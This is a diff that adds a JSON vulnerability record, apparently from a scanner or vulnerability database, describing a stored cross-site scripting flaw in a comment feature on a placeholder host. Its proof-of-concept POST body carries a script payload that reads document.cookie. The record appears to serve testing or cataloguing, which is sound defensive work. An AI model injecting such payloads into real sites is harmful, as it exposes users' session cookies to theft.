@@ -1,0 +1,21 @@
+{
+  "vuln_id": "VULN-2026-0009",
+  "vuln_type": "xss",
+  "cwe": "CWE-79",
+  "title": "评论区存储型 XSS",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "www.example.com", "port": 443},
+  "poc": {
+    "method": "POST",
+    "uri": "https://www.example.com/api/comment",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Content-Type": "application/x-www-form-urlencoded",
+      "Referer": "https://www.example.com/post/1"
+    },
+    "query": {},
+    "body": "content=<script>document.cookie</script>",
+    "client_ip": "198.51.100.142"
+  },
+  "description": "评论内容存储后未转义输出"
+}
